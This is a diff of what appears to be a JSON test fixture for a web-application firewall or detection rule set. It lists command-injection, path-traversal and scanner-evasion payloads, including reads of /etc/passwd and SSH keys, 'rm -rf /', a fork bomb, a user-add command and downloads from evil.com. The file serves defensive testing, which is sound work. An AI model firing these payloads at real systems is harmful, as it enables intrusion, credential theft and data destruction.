+      "text": "------WebKitFormBoundaryABCDEFGIJKLMNOPQ\nContent-Disposition: form-data; name=\"config\"; filename=\"config.yml\"\nContent-Type: text/yaml\n\n... Some content ...\n------WebKitFormBoundaryABCDEFGIJKLMNOPQ\nContent-Disposition: form-data; name=\"image\"; filename=\"test.png\"\nContent-Type: image/png\n\nBINARYDATA\n------WebKitFormBoundaryABCDEFGIJKLMNOPQ--"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0374",
+      "technique": "plain",
+      "text": "{\"foo\" : \";+cat+/e't'*/pa'?s'wd\"}"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0375",
+      "technique": "plain",
+      "text": "<?xml version=\"1.0\"?><root><a probe=\"www.google.com;/bin/ca? /et*/passwd\"></a></root>"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0377",
+      "technique": "plain",
+      "text": "code=1;.\\'shell whoami"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0380",
+      "technique": "plain",
+      "text": "cmd=x%7C%28%20%7B%20V%3Da%20sh%20-c%20id%3B%20%7D%20%29"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0381",
+      "technique": "plain",
+      "text": "code=;c89 -wrapper sh,-c,curl\\ google.com ."
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0382",
+      "technique": "plain",
+      "text": "arg=;'rmt'%20--version"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0383",
+      "technique": "plain",
+      "text": "arg=ifconfig;.+rm+-rf+/;+Something+%26%238222%3BThe+Title%26%238221%3B.+After+space+or+new+line+more+characters"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0385",
+      "technique": "plain",
+      "text": "<?xml version=\"1.0\"?><root><a probe=\"|vi (x\"></a></root>"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0386",
+      "technique": "plain",
+      "text": "/get?arg=%7Cvi%20%28x"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0387",
+      "technique": "plain",
+      "text": "code=;%22curl%22%20http://evil.com"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0388",
+      "technique": "plain",
+      "text": "code=time; chef-vault -i secret"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0389",
+      "technique": "plain",
+      "text": "/get?r=;runcon+-u+unconfined_u+mv+uploads/index.txt+uploads/index.php"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0390",
+      "technique": "plain",
+      "text": "var=`cut crs312``dig 34test`"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0392",
+      "technique": "plain",
+      "text": "code=;vi -c:\\!pwd"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0395",
+      "technique": "plain",
+      "text": "/get?a=whoami;0'0'\""
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0397",
+      "technique": "plain",
+      "text": "/get?x=%60%7E%2B1%60"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0398",
+      "technique": "plain",
+      "text": "/get?x=cmd%7C%7E%2D"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0399",
+      "technique": "plain",
+      "text": "<?xml version=\"1.0\"?><root><a probe=\"&#x7B;l,-lh&#x7D;s\"></a></root>"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0400",
+      "technique": "plain",
+      "text": "<?xml version=\"1.0\"?><root><a probe=\"&#x7B;,echo,#test&#x7D;\"></a></root>"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0402",
+      "technique": "plain",
+      "text": "/get?attackme=%0d%0aEHLO%20test.com"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0403",
+      "technique": "plain",
+      "text": "/get?test=%0d%0aDATA"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0404",
+      "technique": "plain",
+      "text": "<?xml version=\"1.0\"?><root><a probe=\"&#13;&#10;DATA\"></a></root>"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0408",
+      "technique": "plain",
+      "text": "/get?attackme=%0d%0aa001%20EXAMINE%20INBOX"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0412",
+      "technique": "plain",
+      "text": "<?xml version=\"1.0\"?><root><a probe=\"&#13;&#10;A1 QUIT\"></a></root>"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0414",
+      "technique": "plain",
+      "text": "<?xml version=\"1.0\"?><root><a probe=\";ps\"></a></root>"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0418",
+      "technique": "plain",
+      "text": "/get?cmd=%3B%20certutil%20-urlcache%20-f%20http%3A%2F%2Fevil.com%2Fpayload.exe"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0422",
+      "technique": "plain",
+      "text": "/get?view%3Dimage.jpg%26dsquery%20user"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0424",
+      "technique": "plain",
+      "text": "cmd=%3A%28%29%7B+%3A%7C%3A%26+%7D%3B%3A"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0425",
+      "technique": "plain",
+      "text": "var=www.google.com%3Bc%241at%20%2Fetc%242%2Fpasswd"
     },
     {
       "rule": "COMMAND_INJECTION_EXPLOIT",
@@ -92,21 +1160,9 @@
     },
     {
       "rule": "COMMAND_INJECTION_EXPLOIT",
-      "id": "S0082",
+      "id": "S0083",
       "technique": "evasion",
-      "text": "/api/v1/search?q=; ${IFS}cat${IFS}/etc/hosts"
-    },
-    {
-      "rule": "COMMAND_INJECTION_EXPLOIT",
-      "id": "S0084",
-      "technique": "evasion",
-      "text": "/api/v1/search?q=;$(echo Y2F0IC9ldGMvcGFzc3dk | base64 -d)"
-    },
-    {
-      "rule": "COMMAND_INJECTION_EXPLOIT",
-      "id": "S0086",
-      "technique": "evasion",
-      "text": "/api/v1/search?q=\n/usr/bin/id"
+      "text": "|/usr/bin/whoami"
     },
     {
       "rule": "COMMAND_INJECTION_EXPLOIT",
@@ -116,9 +1172,411 @@
     },
     {
       "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0002",
+      "technique": "plain",
+      "text": "%3Becho$IFSIOLXIC$((8%2B16))$(echo$IFSIOLXIC)IOLXIC&"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0003",
+      "technique": "plain",
+      "text": "/api/v1/search?q=\"%26%26echo$IFSRXEECQ$((1%2B1))$(echo$IFSRXEECQ)RXEECQ'"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0011",
+      "technique": "plain",
+      "text": "/api/v1/search?q=%27%26echo$IFSLXYYNO$((16%2B12))$(echo$IFSLXYYNO)LXYYNO%22"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0016",
+      "technique": "plain",
+      "text": "'%7Cecho%20LLJKNH$((3%2B88))$(echo%20LLJKNH)LLJKNH//"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0026",
+      "technique": "plain",
+      "text": "'||echo%20SGXVWY$((48%2B78))$(echo%20SGXVWY)SGXVWY%27"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0027",
+      "technique": "plain",
+      "text": "/api/v1/search?q=%22%3Becho$IFSTCLHEV$((0%2B38))$(echo$IFSTCLHEV)TCLHEV%27"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0030",
+      "technique": "plain",
+      "text": "'%3Becho%20UFYCCQ$((51%2B2))$(echo%20UFYCCQ)UFYCCQ&"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0032",
+      "technique": "plain",
+      "text": "%22echo$IFSWDFJWS$((72%2B66))$(echo$IFSWDFJWS)WDFJWS//"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0206",
+      "technique": "plain",
+      "text": "a)|/usr/bin/id;"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0210",
+      "technique": "plain",
+      "text": "\\n/usr/bin/id|"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0214",
+      "technique": "plain",
+      "text": "a);/usr/bin/id"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0216",
+      "technique": "plain",
+      "text": "\\n/usr/bin/id;"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0217",
+      "technique": "plain",
+      "text": "/api/v1/search?q=\"|/usr/bin/id|\""
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0227",
+      "technique": "plain",
+      "text": "/api/v1/search?q=& net user hacker Password1 /ADD"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0239",
+      "technique": "plain",
+      "text": "/api/v1/search?q=& echo \"<?php include($_GET['page']); ?>\" > rfi.php"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0365",
+      "technique": "plain",
+      "text": "<?xml version=\"1.0\"?><root><a probe=\"$(cmd)\"></a></root>"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0378",
+      "technique": "plain",
+      "text": "code=1;.\\\"shell whoami"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0384",
+      "technique": "plain",
+      "text": "<?xml version=\"1.0\"?><root><a probe=\"ifconfig;. rm -rf /; Something &amp;#8222;The Title&amp;#8221;. After space or new line more characters\"></a></root>"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0393",
+      "technique": "plain",
+      "text": "/get?x=ping``%20127.0.0.1"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0407",
+      "technique": "plain",
+      "text": "textarea=%0d%0aA284%20SEARCH%20CHARSET%20UTF-8%20TEXT%20%7B6%7D"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0411",
+      "technique": "plain",
+      "text": "/get?attackme=%0d%0aQUIT"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0416",
+      "technique": "plain",
+      "text": "{ \";top\":\"foo\" }"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0417",
+      "technique": "plain",
+      "text": "/get?cmd%3D%3B%20regedit%20%2FE%20c%3A%5Cads%5Cfile.txt%3Aregfile.reg%20HKEY_CURRENT_USER%5CMyCustomRegKey"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0419",
+      "technique": "plain",
+      "text": "/get?cmd=Go%20to%20store.%0AAt%20the%20store%2C%20shop."
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0420",
+      "technique": "plain",
+      "text": "/get?cmd=;at%202:00%20\"echo%20test\""
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0421",
+      "technique": "plain",
+      "text": "var=test@coreruleset.org\"|bcdboot %SYSTEMROOT%\\win.ini"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "P0423",
+      "technique": "plain",
+      "text": "cmd=%3B+test%28%29+%7B+test+%7C+test+%26+%7D+test"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
+      "id": "S0084",
+      "technique": "evasion",
+      "text": "/api/v1/search?q=;$(echo Y2F0IC9ldGMvcGFzc3dk | base64 -d)"
+    },
+    {
+      "rule": "COMMAND_INJECTION_EXPLOIT",
       "id": "S0087",
       "technique": "evasion",
       "text": "; w\\hoami"
+    },
+    {
+      "rule": "PATH_TRAVERSAL_INDICATOR",
+      "id": "P0148",
+      "technique": "plain",
+      "text": "/etc/crontab"
+    },
+    {
+      "rule": "PATH_TRAVERSAL_INDICATOR",
+      "id": "P0149",
+      "technique": "plain",
+      "text": "/api/v1/files?name=/etc/vfstab"
+    },
+    {
+      "rule": "PATH_TRAVERSAL_INDICATOR",
+      "id": "P0152",
+      "technique": "plain",
+      "text": "/etc/php.d/dom.ini"
+    },
+    {
+      "rule": "PATH_TRAVERSAL_INDICATOR",
+      "id": "P0153",
+      "technique": "plain",
+      "text": "/api/v1/files?name=/etc/apache2/sites-available/default"
+    },
+    {
+      "rule": "PATH_TRAVERSAL_INDICATOR",
+      "id": "P0156",
+      "technique": "plain",
+      "text": "/var/log/access_log"
+    },
+    {
+      "rule": "PATH_TRAVERSAL_INDICATOR",
+      "id": "P0158",
+      "technique": "plain",
+      "text": "/var/log/apache2/access_log"
+    },
+    {
+      "rule": "PATH_TRAVERSAL_INDICATOR",
+      "id": "P0160",
+      "technique": "plain",
+      "text": "/logs/pure-ftpd.log"
+    },
+    {
+      "rule": "PATH_TRAVERSAL_INDICATOR",
+      "id": "P0161",
+      "technique": "plain",
+      "text": "/api/v1/files?name=/root/.bash_history"
+    },
+    {
+      "rule": "PATH_TRAVERSAL_INDICATOR",
+      "id": "P0164",
+      "technique": "plain",
+      "text": "/private/etc/httpd/httpd.conf.default"
+    },
+    {
+      "rule": "PATH_TRAVERSAL_INDICATOR",
+      "id": "P0167",
+      "technique": "plain",
+      "text": "/api/v1/files?name=..2f..2f..2f..2f..2f..2f..2fetc2fhttpd2flogs2ferror_log"
+    },
+    {
+      "rule": "PATH_TRAVERSAL_INDICATOR",
+      "id": "P0168",
+      "technique": "plain",
+      "text": "/usr/local/php/lib/php.ini"
+    },
+    {
+      "rule": "PATH_TRAVERSAL_INDICATOR",
+      "id": "P0169",
+      "technique": "plain",
+      "text": "/api/v1/files?name=/var/log/access.log"
+    },
+    {
+      "rule": "PATH_TRAVERSAL_INDICATOR",
+      "id": "P0171",
+      "technique": "plain",
+      "text": "/api/v1/files?name=/etc/php4/cgi/php.ini"
+    },
+    {
+      "rule": "PATH_TRAVERSAL_INDICATOR",
+      "id": "P0173",
+      "technique": "plain",
+      "text": "/api/v1/files?name=/usr/local/apache/httpd.conf"
+    },
+    {
+      "rule": "PATH_TRAVERSAL_INDICATOR",
+      "id": "P0174",
+      "technique": "plain",
+      "text": "/etc/my.cnf"
+    },
+    {
+      "rule": "PATH_TRAVERSAL_INDICATOR",
+      "id": "P0176",
+      "technique": "plain",
+      "text": "/usr/local/etc/apache/conf/httpd.conf"
+    },
+    {
+      "rule": "PATH_TRAVERSAL_INDICATOR",
+      "id": "P0177",
+      "technique": "plain",
+      "text": "/api/v1/files?name=/var/local/www/conf/php.ini"
+    },
+    {
+      "rule": "PATH_TRAVERSAL_INDICATOR",
+      "id": "P0183",
+      "technique": "plain",
+      "text": "/api/v1/files?name=/Volumes/webBackup/opt/apache2/conf/httpd.conf"
+    },
+    {
+      "rule": "PATH_TRAVERSAL_INDICATOR",
+      "id": "P0184",
+      "technique": "plain",
+      "text": "c:/wamp/logs/access.log"
+    },
+    {
+      "rule": "PATH_TRAVERSAL_INDICATOR",
+      "id": "P0185",
+      "technique": "plain",
+      "text": "/api/v1/files?name=/usr/local/lib/php.ini"
+    },
+    {
+      "rule": "PATH_TRAVERSAL_INDICATOR",
+      "id": "P0187",
+      "technique": "evasion",
+      "text": "/api/v1/files?name=/etc/logrotate.d/ftp%00"
+    },
+    {
+      "rule": "PATH_TRAVERSAL_INDICATOR",
+      "id": "P0188",
+      "technique": "plain",
+      "text": "/var/log/apache/error.log"
+    },
+    {
+      "rule": "PATH_TRAVERSAL_INDICATOR",
+      "id": "P0190",
+      "technique": "plain",
+      "text": "C:\\MySQL\\data\\mysql.err"
+    },
+    {
+      "rule": "PATH_TRAVERSAL_INDICATOR",
+      "id": "P0191",
+      "technique": "evasion",
+      "text": "/api/v1/files?name=/usr/local/etc/apache/vhosts.conf%00"
+    },
+    {
+      "rule": "PATH_TRAVERSAL_INDICATOR",
+      "id": "P0194",
+      "technique": "plain",
+      "text": "/var/adm/wtmpx"
+    },
+    {
+      "rule": "PATH_TRAVERSAL_INDICATOR",
+      "id": "P0196",
+      "technique": "plain",
+      "text": "/etc/apache2/sites-enabled/000-default"
+    },
+    {
+      "rule": "PATH_TRAVERSAL_INDICATOR",
+      "id": "P0198",
+      "technique": "plain",
+      "text": "/xampp\\apache\\bin\\php.ini"
+    },
+    {
+      "rule": "PATH_TRAVERSAL_INDICATOR",
+      "id": "P0199",
+      "technique": "evasion",
+      "text": "/api/v1/files?name=/etc/apache/conf/httpd.conf%00"
+    },
+    {
+      "rule": "PATH_TRAVERSAL_INDICATOR",
+      "id": "P0200",
+      "technique": "evasion",
+      "text": "/etc/http/httpd.conf%00"
+    },
+    {
+      "rule": "PATH_TRAVERSAL_INDICATOR",
+      "id": "P0202",
+      "technique": "evasion",
+      "text": "/var/log/pure-ftpd/pure-ftpd.log%00"
+    },
+    {
+      "rule": "PATH_TRAVERSAL_INDICATOR",
+      "id": "P0205",
+      "technique": "plain",
+      "text": "/api/v1/files?name=/var/log/syslog.0.gz"
+    },
+    {
+      "rule": "PATH_TRAVERSAL_INDICATOR",
+      "id": "P0248",
+      "technique": "plain",
+      "text": "/./././././././././././boot.ini"
+    },
+    {
+      "rule": "PATH_TRAVERSAL_INDICATOR",
+      "id": "P0253",
+      "technique": "plain",
+      "text": "/api/v1/files?name=C:/inetpub/wwwroot/global.asa"
+    },
+    {
+      "rule": "PATH_TRAVERSAL_INDICATOR",
+      "id": "P0260",
+      "technique": "plain",
+      "text": "C:\\inetpub\\wwwroot\\global.asa"
+    },
+    {
+      "rule": "PATH_TRAVERSAL_INDICATOR",
+      "id": "P0261",
+      "technique": "plain",
+      "text": "/api/v1/files?name=%%35%63%%32%65%%32%65%%35%63%%32%65%%32%65%%35%63%%32%65%%32%65%%35%63%%35%37%%34%39%%34%65%%34%34%%34%66%%35%37%%35%33%%35%63%%37%37%%36%39%%36%65%%32%65%%36%39%%36%65%%36%39"
+    },
+    {
+      "rule": "PATH_TRAVERSAL_INDICATOR",
+      "id": "P0353",
+      "technique": "evasion",
+      "text": "/get?foo=0x2e.%000x2f0x2e.%00/WINDOWS/win.ini"
+    },
+    {
+      "rule": "PATH_TRAVERSAL_INDICATOR",
+      "id": "P0357",
+      "technique": "plain",
+      "text": "/get?foo=arg&path_comp=.ssh/id_rsa"
+    },
+    {
+      "rule": "PATH_TRAVERSAL_INDICATOR",
+      "id": "P0359",
+      "technique": "plain",
+      "text": "/wp-content/error.log"
+    },
+    {
+      "rule": "PATH_TRAVERSAL_INDICATOR",
+      "id": "P0360",
+      "technique": "plain",
+      "text": "/.n8n/config"
     },
     {
       "rule": "PATH_TRAVERSAL_INDICATOR",
@@ -134,21 +1592,75 @@
     },
     {
       "rule": "PATH_TRAVERSAL_INDICATOR",
-      "id": "S0116",
-      "technique": "evasion",
-      "text": "/api/v1/files?name=/etc//passwd"
-    },
-    {
-      "rule": "PATH_TRAVERSAL_INDICATOR",
-      "id": "S0118",
-      "technique": "evasion",
-      "text": "/api/v1/files?name=/etc/pass%77d"
-    },
-    {
-      "rule": "PATH_TRAVERSAL_INDICATOR",
       "id": "S0121",
       "technique": "evasion",
       "text": "/p%72oc/self/environ"
+    },
+    {
+      "rule": "PATH_TRAVERSAL_INDICATOR",
+      "id": "P0150",
+      "technique": "plain",
+      "text": "/etc/php4/apache2/php.ini"
+    },
+    {
+      "rule": "PATH_TRAVERSAL_INDICATOR",
+      "id": "P0154",
+      "technique": "plain",
+      "text": "/var/adm/ras/bootlog"
+    },
+    {
+      "rule": "PATH_TRAVERSAL_INDICATOR",
+      "id": "P0163",
+      "technique": "plain",
+      "text": "/api/v1/files?name=Li4vLi4vLi4vZXRjL3Bhc3N3ZCUwMA=="
+    },
+    {
+      "rule": "PATH_TRAVERSAL_INDICATOR",
+      "id": "P0166",
+      "technique": "plain",
+      "text": "/etc/httpd/php.ini"
+    },
+    {
+      "rule": "PATH_TRAVERSAL_INDICATOR",
+      "id": "P0170",
+      "technique": "plain",
+      "text": "/etc/httpd/logs/acces_log"
+    },
+    {
+      "rule": "PATH_TRAVERSAL_INDICATOR",
+      "id": "P0182",
+      "technique": "plain",
+      "text": "/usr/local/pureftpd/etc/pureftpd.pdb"
+    },
+    {
+      "rule": "PATH_TRAVERSAL_INDICATOR",
+      "id": "P0189",
+      "technique": "evasion",
+      "text": "/api/v1/files?name=/var/log/exim/paniclog%00"
+    },
+    {
+      "rule": "PATH_TRAVERSAL_INDICATOR",
+      "id": "P0193",
+      "technique": "plain",
+      "text": "/api/v1/files?name=C:\\logs\\httpd\\access_log"
+    },
+    {
+      "rule": "PATH_TRAVERSAL_INDICATOR",
+      "id": "P0201",
+      "technique": "plain",
+      "text": "/api/v1/files?name=/var/www/config.php"
+    },
+    {
+      "rule": "PATH_TRAVERSAL_INDICATOR",
+      "id": "P0355",
+      "technique": "plain",
+      "text": "/get?a=..;.\\.;\\."
+    },
+    {
+      "rule": "PATH_TRAVERSAL_INDICATOR",
+      "id": "P0358",
+      "technique": "plain",
+      "text": "/get/backup.sql.zip"
     },
     {
       "rule": "PATH_TRAVERSAL_INDICATOR",
@@ -157,10 +1669,10 @@
       "text": "/etc/./passwd"
     },
     {
-      "rule": "NETWORK_RECON_SCANNER",
-      "id": "S0144",
+      "rule": "PATH_TRAVERSAL_INDICATOR",
+      "id": "S0118",
       "technique": "evasion",
-      "text": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 Chrome/120.0 Safari/537.36"
+      "text": "/api/v1/files?name=/etc/pass%77d"
     },
     {
       "rule": "NETWORK_RECON_SCANNER",
@@ -170,15 +1682,21 @@
     },
     {
       "rule": "NETWORK_RECON_SCANNER",
-      "id": "S0146",
-      "technique": "evasion",
-      "text": "n-m-a-p scripting"
-    },
-    {
-      "rule": "NETWORK_RECON_SCANNER",
       "id": "S0147",
       "technique": "evasion",
       "text": "s q l m a p"
+    },
+    {
+      "rule": "NETWORK_RECON_SCANNER",
+      "id": "S0148",
+      "technique": "evasion",
+      "text": "Nik\u200bto/2.1.6"
+    },
+    {
+      "rule": "NETWORK_RECON_SCANNER",
+      "id": "S0146",
+      "technique": "evasion",
+      "text": "n-m-a-p scripting"
     }
   ],
   "false_positives": [
